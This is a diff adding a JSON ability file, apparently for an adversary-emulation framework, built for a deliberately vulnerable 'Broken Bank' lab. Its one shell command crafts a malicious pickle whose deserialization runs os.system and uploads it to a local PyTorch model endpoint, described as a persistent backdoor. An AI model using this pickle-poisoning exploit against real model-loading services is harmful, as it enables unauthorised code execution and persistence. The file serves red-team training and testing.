@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "e232fce0-b866-4141-83e5-fc9ffc5c0edf",
+    "tactic":  "impact",
+    "technique_name":  "Data Manipulation",
+    "technique_id":  "T1565",
+    "name":  "BB-PicklePoison",
+    "description":  "Upload malicious pickle file as ML model to establish persistent backdoor post-remediation [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "python3 -c \"import pickle,os; open(\u0027/tmp/evil.pkl\u0027,\u0027wb\u0027).write(pickle.dumps(type(\u0027x\u0027,(object,),{\u0027__reduce__\u0027:lambda s:(os.system,(\u0027id\u0027,))})()))\" 2\u003e/dev/null; curl -s -X POST http://localhost:8888/pytorch -F \u0027file=@/tmp/evil.pkl\u0027 2\u003e/dev/null",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "impact"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
